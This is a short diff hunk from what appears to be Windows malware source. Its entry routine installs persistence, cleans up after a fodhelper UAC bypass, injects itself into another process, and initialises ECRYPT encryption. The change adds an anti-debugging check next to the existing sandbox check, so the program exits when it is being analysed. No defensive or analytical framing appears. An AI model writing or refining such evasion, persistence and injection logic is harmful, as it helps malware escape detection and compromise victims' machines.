@@ -868,7 +868,7 @@ void entry() {
       if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
-    if (!_is_forced() && (_sandbox())) ExitProcess(0);
+    if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0);
     ECRYPT_init();
     _mem_initialize();
 
